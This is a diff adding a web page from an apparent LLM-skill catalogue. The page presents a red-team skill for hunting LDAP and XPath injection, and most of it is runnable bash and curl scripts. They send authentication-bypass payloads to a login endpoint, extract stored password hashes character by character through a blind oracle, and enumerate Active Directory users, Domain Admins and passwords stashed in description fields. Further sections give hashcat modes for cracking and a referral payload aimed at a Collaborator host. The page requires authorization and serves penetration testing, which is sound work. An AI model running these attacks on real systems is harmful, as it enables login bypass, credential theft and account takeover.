@@ -1,0 +1,174 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt LDAP Injection and XPath Injection — authentication bypass, blind char-by-char attribute exfiltration, AD user/group enumeration, XML-store XPath bypass. Covers the LDAP special-character set (* ( ) \\ NUL /), searc">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-LDAP — LDAP Injection &amp; XPath Injection · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-LDAP — LDAP Injection &amp; XPath Injection</h1>
+<p class="lede">Hunt LDAP Injection and XPath Injection — authentication bypass, blind char-by-char attribute exfiltration, AD user/group enumeration, XML-store XPath bypass. Covers the LDAP special-character set (* ( ) \\ NUL /), searc</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-ldap-e49910c4b1/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-ldap-e49910c4b1-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ldap/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ldap/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><blockquote><p>Grounding note: LDAP injection is rarely disclosed with verbatim payloads on public platforms (most live on internal-pentest reports). This skill is grounded in the <strong>OWASP LDAP Injection Prevention / Testing Guide (WSTG-INPV-06)</strong>, <strong>PortSwigger Web Security Academy (LDAP injection)</strong>, and the <strong>RFC 4515</strong> filter grammar — all publicly verifiable references rather than invented HackerOne IDs. Do not cite a report you cannot link.</p></blockquote><h4>When to Use</h4><ul><li>Target uses LDAP/AD authentication, corporate SSO with a directory backend, an address-book/people-search API.</li><li>XML-based data stores queried with XPath.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>hashcat</code>, <code>ldapsearch</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# ALWAYS capture a control response first — you compare everything to this.
+BASE=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}|%{size_download}|%{time_total}&quot; \
+  -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;validlookinguser&quot;,&quot;password&quot;:&quot;wrongpass&quot;}&#x27;)
+echo &quot;BASELINE (valid-format, wrong pw): $BASE&quot;
+
+# Send a single unbalanced paren. A SAFE (escaping) app → identical baseline.
+# An INJECTABLE app → 500 / filter-syntax error / different size.
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;test)&quot;,&quot;password&quot;:&quot;x&quot;}&#x27; | grep -iE \
+  &quot;naming|InvalidSearchFilter|error code 49|Bad search filter|jndi|ldap_search&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>LDAP injection that bypasses authentication = <strong>Critical</strong>. Blind attribute exfiltration of credentials/secrets = <strong>High</strong>. AD enumeration alone = Medium-High.</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>LDAP auth bypass</strong> — close the <code>uid</code> filter and append an always-true OR so the<br>bind/search returns the admin entry without a valid password.</li><li><strong>Blind attribute exfil</strong> — char-by-char extraction of an attribute value via a<br>boolean oracle (login success/failure, result count, or response length).</li><li><strong>userPassword hash exfil (non-AD only)</strong> — on OpenLDAP/389-DS the<br><code>userPassword</code> attribute can hold <code>{SSHA}</code>/<code>{CRYPT}</code> hashes that ARE readable<br>by query. See the AD-vs-generic warning below.</li><li><strong>XPath injection auth bypass</strong> — <code>&#x27; or &#x27;1&#x27;=&#x27;1</code> against XML-backed auth.</li></ul><hr><h4>CRITICAL — Active Directory vs generic LDAP</h4><p>Do <strong>not</strong> conflate the two. They behave very differently:</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left"></th><th scope="col" style="text-align:left">Generic LDAP (OpenLDAP, 389-DS, ApacheDS)</th><th scope="col" style="text-align:left">Active Directory</th></tr></thead><tbody><tr><td style="text-align:left">Password attribute</td><td style="text-align:left"><code>userPassword</code> — may hold <code>{SSHA}</code>/<code>{MD5}</code>/<code>{CRYPT}</code> and <strong>is readable</strong> if ACL allows</td><td style="text-align:left"><code>unicodePwd</code> — <strong>write-only</strong>, never returned by any search</td></tr><tr><td style="text-align:left">Hash exfil via injection</td><td style="text-align:left"><strong>Possible</strong> where ACLs leak <code>userPassword</code></td><td style="text-align:left"><strong>Not possible</strong> — there is no readable hash attribute over LDAP</td></tr><tr><td style="text-align:left">Useful enum attrs</td><td style="text-align:left"><code>uid</code>, <code>cn</code>, <code>mail</code>, <code>userPassword</code></td><td style="text-align:left"><code>sAMAccountName</code>, <code>userPrincipalName</code>, <code>mail</code>, <code>memberOf</code>, <code>description</code> (often holds plaintext secrets!)</td></tr></tbody></table></div><p><strong>Do not tell a reader that blind LDAP injection yields AD password hashes — it does not.</strong> <code>unicodePwd</code> is write-only. Against AD, the win is enumeration (<code>sAMAccountName</code>, <code>memberOf</code>, <code>description</code>/<code>info</code> fields that admins misuse to store passwords) and auth bypass — not hash dumping. The hash-exfil technique applies <strong>only</strong> to non-AD directories exposing <code>userPassword</code>.</p><hr><h4>Attack Surface Signals</h4><pre><code>Corporate SSO / intranet login pages (often legacy Java/Spring/PHP)
+Windows + IIS + &quot;integrated&quot; directory auth
+/api/ldap/*  /api/directory/*  /people  /address-book  /search?dir=
+&quot;Find a colleague&quot; / org-chart / employee-search features
+XML-backed config or auth → XPath injection candidate
+Error strings that confirm an LDAP backend:
+  javax.naming.NameNotFoundException
+  javax.naming.directory.InvalidSearchFilterException
+  LDAP: error code 49 - 80090308  (AD invalid creds / bind failure)
+  com.sun.jndi.ldap.*  /  System.DirectoryServices  /  ldap_search():
+  &quot;Bad search filter&quot;  /  net.ldap (Go)  /  python-ldap SERVER_DOWN</code></pre><hr><h4>LDAP filter grammar (RFC 4515) — why injection works</h4><p>A login filter is typically built by string-concat:</p><pre><code>(&amp;(uid=&lt;USERNAME&gt;)(userPassword=&lt;PASSWORD&gt;))</code></pre><p><code>&amp;</code> = AND, <code>|</code> = OR, <code>!</code> = NOT. <strong>Filters are prefix/Polish notation</strong> — the operator comes first and every sub-filter is parenthesised. To inject you must (a) escape the current <code>(uid=...)</code> group, (b) inject your own logic, and (c) leave the overall parenthesis count <strong>balanced</strong> or the server throws a filter-syntax error instead of executing.</p><h5>The special-character set — TEST EACH ONE</h5><p>These characters are syntactically meaningful and MUST be escaped by a safe app (RFC 4515 §3). If the app reflects an error or behaves differently when you send them raw, the input is unescaped → injectable:</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Char</th><th scope="col" style="text-align:left">Filter escape</th><th scope="col" style="text-align:left">Why it matters</th></tr></thead><tbody><tr><td style="text-align:left"><code>*</code></td><td style="text-align:left"><code>\2a</code></td><td style="text-align:left">wildcard — matches any value</td></tr><tr><td style="text-align:left"><code>(</code></td><td style="text-align:left"><code>\28</code></td><td style="text-align:left">opens a filter group</td></tr><tr><td style="text-align:left"><code>)</code></td><td style="text-align:left"><code>\29</code></td><td style="text-align:left">closes a filter group</td></tr><tr><td style="text-align:left"><code>\</code></td><td style="text-align:left"><code>\5c</code></td><td style="text-align:left">escape char itself</td></tr><tr><td style="text-align:left">NUL</td><td style="text-align:left"><code>\00</code></td><td style="text-align:left">string terminator — truncates filter in C-backed servers</td></tr><tr><td style="text-align:left"><code>/</code></td><td style="text-align:left">(DN context)</td><td style="text-align:left">RDN separator — relevant for DN injection</td></tr></tbody></table></div><p><strong>Search-filter context vs DN injection</strong> are different bugs:</p><ul><li><strong>Search-filter injection</strong> (most common): your input lands inside a<br><code>(attr=VALUE)</code> filter. Payloads use <code>* ( ) &amp; | !</code>.</li><li><strong>DN injection</strong>: your input is concatenated into a Distinguished Name<br>(<code>uid=VALUE,ou=people,dc=corp</code>). Here <code>,</code> <code>=</code> <code>+</code> <code>&quot;</code> <code>\</code> <code>&lt;</code> <code>&gt;</code> <code>;</code> and <code>/</code><br>matter, and a <code>*</code> is NOT a wildcard. Test both — the payloads do not transfer.</li></ul><hr><h4>Step-by-Step Hunting Methodology</h4><h5>Phase 1 — Confirm an LDAP backend (baseline first)</h5><pre><code class="language-bash"># ALWAYS capture a control response first — you compare everything to this.
+BASE=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}|%{size_download}|%{time_total}&quot; \
+  -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;validlookinguser&quot;,&quot;password&quot;:&quot;wrongpass&quot;}&#x27;)
+echo &quot;BASELINE (valid-format, wrong pw): $BASE&quot;
+
+# Send a single unbalanced paren. A SAFE (escaping) app → identical baseline.
+# An INJECTABLE app → 500 / filter-syntax error / different size.
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;test)&quot;,&quot;password&quot;:&quot;x&quot;}&#x27; | grep -iE \
+  &quot;naming|InvalidSearchFilter|error code 49|Bad search filter|jndi|ldap_search&quot;</code></pre><p>A lone <code>)</code> that produces a syntax error/500 while a balanced payload does not is the cleanest LDAP-injection tell — note it, you will need it as proof.</p><h5>Phase 2 — Auth-bypass payloads (balance your parentheses)</h5><pre><code class="language-bash"># Target filter assumed: (&amp;(uid=USERNAME)(userPassword=PASSWORD))
+# Goal: make the uid sub-filter always-true and neutralise the password clause.
+
+# Wildcard-everything (works when password clause is dropped by a trailing comment-like break):
+#   username = *)(uid=*))(|(uid=*    password = anything
+# Always-true admin (OR uid=*):
+#   username = admin)(|(uid=*)       (note: leaves one extra &#x27;)&#x27; — see below)
+# NUL-truncate the password clause (C-backed servers):
+#   username = admin)(uid=*))%00      password = x
+
+USERNAME_PAYLOADS=(
+  &#x27;admin))(|(uid=*&#x27;        # close uid + close &amp;, open OR uid=* — balance check below
+  &#x27;*)(uid=*))(|(uid=*&#x27;     # full always-true, self-balancing classic
+  &#x27;admin)(!(userPassword=ZZZ))&#x27;  # AND NOT a password that is never set → always true
+  &#x27;admin*&#x27;                 # simple wildcard suffix — try first, lowest noise
+)
+
+for P in &quot;${USERNAME_PAYLOADS[@]}&quot;; do
+  R=$(curl --max-time 30 --connect-timeout 10 -s -w &quot;|%{http_code}|%{size_download}&quot; -X POST https://$TARGET/api/login \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;username\&quot;:$(python3 -c &#x27;import json,sys;print(json.dumps(sys.argv[1]))&#x27; &quot;$P&quot;),\&quot;password\&quot;:\&quot;anything\&quot;}&quot;)
+  echo &quot;PAYLOAD: $P&quot;
+  echo &quot;RESP:    ${R: -40}&quot;
+  echo &quot;BASE:    $BASE   &lt;-- compare http_code+size to rule out false positive&quot;
+  echo &quot;---&quot;
+done</code></pre><p><strong>Parenthesis-balancing rule of thumb:</strong> count <code>(</code> minus <code>)</code> in the <em>resulting</em> full filter, not just your payload. If the app appends <code>)(userPassword=...))</code> after your input, leave the right number of trailing <code>)</code> so the final string is balanced. An unbalanced filter = syntax error = NOT a bypass (false positive).</p><h5>Phase 3 — Blind exfil with a CONTROLLED oracle (not raw byte-count)</h5><p>Raw <code>size_download</code> diffing is noise-prone (WAF banners, CSRF tokens, timestamps, length-jitter on the injected char itself). Use a <strong>paired true/false control</strong> so the oracle is the <em>response</em>, not the absolute size.</p><pre><code class="language-bash"># Oracle pair: a known-TRUE filter and a known-FALSE filter on a public attr.
+# TRUE : admin)(uid=*))(|(uid=*     -&gt; entry exists
+# FALSE: admin)(uid=NONEXIST_ZZZ))(|(uid=NONEXIST_ZZZ
+probe () {  # $1 = filter-tail payload -&gt; prints normalized size
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{size_download}&quot; -X POST https://$TARGET/api/login \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;username\&quot;:\&quot;$1\&quot;,\&quot;password\&quot;:\&quot;x\&quot;}&quot;
+}
+T=$(probe &#x27;admin)(uid=*))(|(uid=*&#x27;)
+F=$(probe &#x27;admin)(uid=NONEXIST_ZZZ))(|(uid=NONEXIST_ZZZ&#x27;)
+echo &quot;TRUE-class size=$T  FALSE-class size=$F&quot;
+[ &quot;$T&quot; = &quot;$F&quot; ] &amp;&amp; { echo &quot;No length oracle — try a STATUS or BODY-MARKER oracle, or OOB.&quot;; exit; }
+
+# Now extract char-by-char. The boolean test compares against $T/$F, NOT a guess.
+# Filter: (&amp;(uid=admin)(userPassword=&lt;PREFIX&gt;&lt;CHAR&gt;*))  on a NON-AD directory.
+PREFIX=&quot;&quot;
+for pos in $(seq 1 32); do
+  for C in {a..z} {A..Z} {0..9} &#x27;$&#x27; &#x27;/&#x27; &#x27;.&#x27; &#x27;+&#x27; &#x27;=&#x27; &#x27;{&#x27; &#x27;}&#x27;; do
+    S=$(probe &quot;admin)(userPassword=${PREFIX}${C}*))(|(uid=*&quot;)
+    if [ &quot;$S&quot; = &quot;$T&quot; ]; then PREFIX=&quot;${PREFIX}${C}&quot;; echo &quot;[$pos] -&gt; $PREFIX&quot;; break; fi
+  done
+done
+echo &quot;RECOVERED: $PREFIX&quot;</code></pre><p>False-positive guards for blind exfil:</p><ul><li><strong>Repeat each positive char 3x</strong> and confirm the size is stable — length-jitter<br>from the attacker-controlled char itself is the #1 false positive.</li><li>Confirm the <strong>FALSE control still returns the FALSE size</strong> after each round (the<br>app didn&#x27;t just start erroring on every request — WAF block looks like a match).</li><li>If body length is unreliable, switch the oracle to <strong>HTTP status</strong>, a **body<br>marker string<strong> (<code>&quot;Invalid credentials&quot;</code> present/absent), or </strong>timing** with a<br>heavy filter — but only after establishing a stable baseline delta.</li></ul><h5>Phase 4 — XPath injection (XML-backed auth)</h5><pre><code class="language-bash"># Normal: //users/user[name/text()=&#x27;ADMIN&#x27; and password/text()=&#x27;PASS&#x27;]
+# Bypass closes the name predicate and OR-trues the whole expression.
+XPATH_PAYLOADS=(
+  &quot;&#x27; or &#x27;1&#x27;=&#x27;1&quot;
+  &quot;&#x27; or &#x27;&#x27;=&#x27;&quot;
+  &quot;admin&#x27; or &#x27;1&#x27;=&#x27;1&#x27; or &#x27;a&#x27;=&#x27;b&quot;     # keeps quoting balanced
+  &quot;x&#x27;] | //user/* | //user[name()=&#x27;x&quot;  # blind: dump all user nodes (XPath has no comments)
+  &quot;*[contains(name(),&#x27;pass&#x27;)]&quot;          # node-name discovery
+)
+for P in &quot;${XPATH_PAYLOADS[@]}&quot;; do
+  E=$(python3 -c &#x27;import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1]))&#x27; &quot;$P&quot;)
+  R=$(curl --max-time 30 --connect-timeout 10 -s -w &quot;|%{http_code}|%{size_download}&quot; -X POST https://$TARGET/api/login \
+    --data-urlencode &quot;username=$P&quot; --data-urlencode &quot;password=x&quot;)
+  echo &quot;$P  -&gt;  ${R: -24}&quot;
+done
+# XPath has NO comment syntax — you must keep quotes/brackets balanced, unlike SQLi.</code></pre><h5>Phase 5 — AD enumeration via wildcard (count oracle, with control)</h5><pre><code class="language-bash"># Establish that prefix=&#x27;zzqx&#x27; (unlikely) returns ~0 and prefix=&#x27;a&#x27; returns more.
+# A directory that returns the SAME count for both is NOT leaking via wildcard.
+count () { curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/directory/search \
+  -H &quot;Content-Type: application/json&quot; -d &quot;{\&quot;filter\&quot;:\&quot;(sAMAccountName=$1*)\&quot;}&quot; \
+  | python3 -c &#x27;import sys,json;d=json.load(sys.stdin);print(len(d.get(&quot;results&quot;,d.get(&quot;users&quot;,[]))))&#x27; 2&gt;/dev/null; }
+CTRL=$(count &quot;zzqx_unlikely&quot;)
+echo &quot;control count (should be ~0): $CTRL&quot;
+for L in {a..z}; do echo &quot;$L* -&gt; $(count $L)  (vs control $CTRL)&quot;; done
+# Then pivot to memberOf / description for privileged accounts:
+#   (&amp;(sAMAccountName=*)(memberOf=*Domain Admins*))
+#   (description=*pw*)   (description=*pass*)   — admins stash secrets here</code></pre><h5>Phase 6 — Tooling &amp; OOB confirmation</h5><pre><code class="language-bash"># Validate the inferred filter directly if you ever get LDAP creds / a bind:
+ldapsearch -x -H ldap://$AD_HOST -D &quot;CORP\\user&quot; -w &quot;$PW&quot; \
+  -b &quot;dc=corp,dc=local&quot; &quot;(&amp;(objectClass=user)(sAMAccountName=admin*))&quot; sAMAccountName memberOf
+
+# Burp: Intruder over the char set for blind exfil; the Web Security Academy
+# &quot;Blind LDAP injection&quot; labs mirror the Phase-3 oracle exactly.
+# OOB (rare but decisive): some JNDI/LDAP stacks resolve a referral. If you can
+# inject a referral/URL the server dereferences, point it at Collaborator:
+#   (uid=*))(referral=ldap://&lt;COLLAB&gt;/x)   — a DNS/LDAP hit at Collaborator
+# is server-side proof with zero ambiguity. Treat any Collaborator interaction
+# as the gold-standard confirmation for otherwise-blind cases.</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">LDAP finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Auth-bypass (always-true filter)</td><td style="text-align:left">Admin/SSO panel as first directory entry</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">AD enumeration (<code>sAMAccountName</code>)</td><td style="text-align:left">Username list → password spray / credential stuffing</td><td style="text-align:left">Mass-ATO risk</td></tr><tr><td style="text-align:left"><code>memberOf</code> enumeration</td><td style="text-align:left">Identify Domain Admins → targeted phishing/spray</td><td style="text-align:left">Targeted compromise</td></tr><tr><td style="text-align:left"><code>description</code>/<code>info</code> field read</td><td style="text-align:left">Plaintext creds admins stashed there</td><td style="text-align:left">Direct credential leak</td></tr><tr><td style="text-align:left">Blind exfil of <code>userPassword</code> <strong>(non-AD only)</strong></td><td style="text-align:left"><code>{SSHA}</code> (salted SHA-1) → hashcat <code>-m 111</code> (<code>{SSHA256}</code>=1411, <code>{SSHA512}</code>=1711); <code>{CRYPT}</code> → mode depends on the <code>$id$</code> prefix (<code>$1$</code>=500, <code>$6$</code>=1800) → offline crack</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">LDAP referral → Collaborator</td><td style="text-align:left">Server-side request / internal directory reach</td><td style="text-align:left">SSRF-class, confirms blind</td></tr></tbody></table></div><blockquote><p>AD has no readable password attribute — do not list &quot;extract AD hashes&quot; as a chain. Against AD, the credential win comes from <code>description</code>/<code>info</code> misuse or from enumerated usernames feeding a spray, never from <code>unicodePwd</code>.</p></blockquote><hr><h4>Validation — rule out the false positive BEFORE you report</h4><p>A &quot;bypass&quot; or &quot;match&quot; is only real once you have eliminated syntax-error, WAF-block, and length-jitter explanations.</p><ul><li><input type="checkbox" disabled> <strong>Auth bypass:</strong> the always-true payload returns a **valid authenticated<br>session** (session cookie + access to a post-login resource), and the same<br>request with one paren removed returns a <strong>filter-syntax error</strong> — proving<br>the filter parsed and executed, not that the app fell open on every input.</li><li><input type="checkbox" disabled> <strong>Negative control:</strong> an equivalently-shaped but logically-FALSE payload<br>(<code>)(uid=NONEXISTENT_ZZZ)</code>) returns the <strong>failure</strong> response. If both<br>true-class and false-class &quot;succeed&quot;, you found a broken endpoint, not LDAP<br>injection.</li><li><input type="checkbox" disabled> <strong>Blind exfil:</strong> each recovered char reproduces 3x with stable size; the<br>FALSE control still reads FALSE between rounds; recovered value verified by<br>a direct lookup or by the auth-bypass payload that uses it.</li><li><input type="checkbox" disabled> <strong>XPath:</strong> quotes/brackets remained balanced (no 500), and the bypass logged<br>in to a real account context — not just a different error page.</li><li><input type="checkbox" disabled> <strong>OOB where possible:</strong> a Collaborator DNS/LDAP interaction from a referral<br>payload is decisive for blind cases — prefer it over length-only inference.</li><li><input type="checkbox" disabled> <strong>AD claim discipline:</strong> if you say &quot;AD&quot;, you enumerated AD-specific attrs<br>(<code>sAMAccountName</code>/<code>memberOf</code>); never claim AD hash exfil.</li></ul><p><strong>Severity:</strong></p><ul><li>Auth bypass landing as admin/privileged directory entry: <strong>Critical</strong></li><li><code>userPassword</code> hash exfil (non-AD) or <code>description</code>-field credential read: <strong>High</strong></li><li>AD user/group enumeration only: <strong>Medium-High</strong></li><li>Blind boolean oracle confirmed but no useful attribute reachable: <strong>Medium</strong></li></ul><h4>Pitfalls</h4><ul><li><strong>Anonymous LDAP bind without sensitive attributes</strong> — anonymous bind returning public directory info is normal. Need PII, credentials, or membership data.</li><li><strong>LDAP injection without authentication bypass</strong> — blind LDAP injection that only returns true/false is harder to exploit. Need data exfiltration or auth bypass.</li><li><strong>LDAPS not enforced but on internal network</strong> — plaintext LDAP on internal networks is common. Only a finding on public-facing services.</li><li><strong>NTLM from LDAP without relay path</strong> — capturing NTLM hashes from LDAP is valuable only if there&#x27;s a relay target.</li></ul><hr><h4>Verification</h4><ul><li>Every finding compares an injected request against a baseline request and shows the behavioral delta.</li><li>Blind or error-based claims require a reproducible oracle (error text, timing, or attribute-count change), not one anomalous response.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>password-spray-methodology</code></strong> — Universal password spray pipeline across all protocols + error code differentials</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ldap">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-ldap</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9fff063f17815dca9418f2c98c05012eb2476fe8c4eb67549539cc3c8e6f3881</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
